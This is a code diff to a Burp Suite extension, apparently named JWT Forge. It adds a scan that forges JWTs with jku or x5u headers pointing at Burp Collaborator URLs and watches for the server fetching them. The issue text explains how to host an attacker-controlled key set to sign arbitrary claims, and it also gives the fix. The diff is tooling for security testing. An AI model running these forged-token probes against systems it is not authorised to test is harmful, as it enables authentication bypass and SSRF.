@@ -259,6 +259,7 @@ public class JwtForgeExtension implements BurpExtension {
                             baseline, Issues.markRequest(control, j.invalidSignature()), Issues.markRequest(rr, a.token())));
                 }
             }
+            issues.addAll(keyUrlFetch(base, req, j, http, baseline, control));
             // Algorithm confusion with the server's own published key: RS/PS tokens only, keys found automatically.
             String alg = j.alg().toUpperCase();
             if (alg.startsWith("RS") || alg.startsWith("PS")) {
@@ -289,6 +290,82 @@ public class JwtForgeExtension implements BurpExtension {
         public ConsolidationAction consolidateIssues(AuditIssue a, AuditIssue b) {
             return Issues.consolidate(a, b);
         }
+    }
+
+    private volatile burp.api.montoya.collaborator.CollaboratorClient collab;
+    private volatile boolean collabTried;
+    private final java.util.Set<String> keyUrlTested = ConcurrentHashMap.newKeySet();
+
+    private burp.api.montoya.collaborator.CollaboratorClient collab() {
+        if (!collabTried) {
+            collabTried = true;
+            try {
+                collab = api.collaborator().createClient();
+            } catch (Exception e) {
+                api.logging().logToOutput("JWT Forge: Burp Collaborator not available (" + e.getMessage() + "); jku/x5u fetch test disabled.");
+            }
+        }
+        return collab;
+    }
+
+    /**
+     * jku / x5u injection, detected out-of-band: each header points at a fresh Collaborator URL. A server that downloads keys
+     * from a URL named in the token can be fed the attacker's own key set — every claim becomes forgeable. Once per endpoint.
+     */
+    List<AuditIssue> keyUrlFetch(HttpRequestResponse base, HttpRequest req, Jwt j, Http http, HttpRequestResponse baseline, HttpRequestResponse control) {
+        List<AuditIssue> issues = new ArrayList<>();
+        var client = collab();
+        if (client == null || !keyUrlTested.add(req.method() + " " + Net.origin(req) + req.pathWithoutQuery())) return issues;
+        Map<String, Object[]> sent = new java.util.LinkedHashMap<>();
+        for (String header : new String[]{"jku", "x5u"}) {
+            String host;
+            try {
+                host = client.generatePayload().toString();
+            } catch (Exception e) {
+                return issues;
+            }
+            Jwt.Attack a = j.jku("https://" + host + "/.well-known/jwks.json", header);
+            HttpRequestResponse rr = Net.send(http, replaceToken(req, j.raw, a.token()));
+            if (rr != null) sent.put(host, new Object[]{header, a, rr});
+        }
+        Map<String, burp.api.montoya.collaborator.InteractionType> seen = new java.util.LinkedHashMap<>();
+        for (int attempt = 0; attempt < 3 && seen.size() < sent.size(); attempt++) {
+            Workers.sleep(1500);
+            for (String host : sent.keySet()) {
+                try {
+                    for (var i : client.getInteractions(burp.api.montoya.collaborator.InteractionFilter.interactionPayloadFilter(host)))
+                        if (i.type() == burp.api.montoya.collaborator.InteractionType.HTTP || !seen.containsKey(host)) seen.put(host, i.type());
+                } catch (Exception ignored) {
+                    // keep polling the other payload
+                }
+            }
+        }
+        for (Map.Entry<String, Object[]> e : sent.entrySet()) {
+            var type = seen.get(e.getKey());
+            if (type == null) continue;
+            String header = (String) e.getValue()[0];
+            Jwt.Attack a = (Jwt.Attack) e.getValue()[1];
+            HttpRequestResponse rr = (HttpRequestResponse) e.getValue()[2];
+            boolean httpFetch = type == burp.api.montoya.collaborator.InteractionType.HTTP;
+            boolean accepted = accepted(baseline, rr) && !accepted(baseline, control);
+            issues.add(Issues.issue("JWT " + header + " header URL " + (httpFetch ? "fetched" : "resolved") + " by the server",
+                    "The token's " + Issues.code(header) + " header was set to " + Issues.code("https://" + e.getKey() + "/.well-known/jwks.json")
+                            + " and the server made a <b>" + type.name() + "</b> interaction with that host. "
+                            + (httpFetch ? "It downloads verification keys from a URL chosen by the token: host a JWKS with your own RSA key there "
+                            + "(JWT Forge → <i>jku / x5u</i> tool) and sign any claims you like. The same flaw is also a blind SSRF."
+                            : "Only DNS was observed; the download may be blocked by egress filtering.")
+                            + (accepted ? "<br><br>The forged token was even accepted as-is." : "")
+                            + "<br><br><b>Forged token:</b> " + Issues.code(a.token()),
+                    "Never fetch keys from URLs in the token. Use a fixed, server-side JWKS URL (or an allow-list) and pin the algorithm.",
+                    BG, base, httpFetch ? AuditIssueSeverity.HIGH : AuditIssueSeverity.MEDIUM,
+                    httpFetch ? AuditIssueConfidence.FIRM : AuditIssueConfidence.TENTATIVE,
+                    baseline, Issues.markRequest(rr, a.token())));
+        }
+        return issues;
+    }
+
+    private static boolean accepted(HttpRequestResponse baseline, HttpRequestResponse test) {
+        return Similarity.samePage(Net.status(baseline), Net.body(baseline), Net.status(test), Net.body(test), 0.92);
     }
 
     private final Map<String, Map<String, String>> keysByOrigin = new ConcurrentHashMap<>();
